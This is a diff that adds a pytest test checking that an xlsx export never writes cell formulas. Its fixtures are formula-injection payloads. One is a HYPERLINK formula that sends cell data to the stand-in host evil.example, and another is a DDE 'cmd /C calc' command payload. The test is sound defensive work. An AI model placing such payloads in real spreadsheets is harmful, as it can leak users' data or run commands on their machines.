@@ -356,3 +356,19 @@ def test_delete_entry(store):
     assert store.audit_entries()[0]["detail"] == "reason: entered twice"
     with pytest.raises(ValueError):
         store.delete_entry(entry_id, "boss", "again")
+
+
+def test_export_never_writes_formulas(store, tmp_path):
+    form = FormTemplate.model_validate({**DRUG_TEST.model_dump(), "fields": [
+        {**f.model_dump(), "label": "=SUM(1,1)" if f.key == "department" else f.label} for f in DRUG_TEST.fields]})
+    store.save_form(form, "tester")
+    attack = '=HYPERLINK("http://evil.example/?"&A2,"Click")'
+    store.add_entry(form, normalize(form, {**GOOD, "name": attack, "notes": "@SUM(1+1)"}), "=cmd|' /C calc'!A0",
+                    source_file="=1+cmd.png")
+    path = tmp_path / "out.xlsx"
+    store.export_xlsx(str(path), form)
+    ws = load_workbook(path).active
+    cells = [c for row in ws.iter_rows() for c in row]
+    assert all(c.data_type != "f" for c in cells)
+    values = {c.value for c in cells}
+    assert {attack, "=SUM(1,1)", "=1+cmd.png", "=cmd|' /C calc'!A0", "@SUM(1+1)"} <= values  # text kept exactly
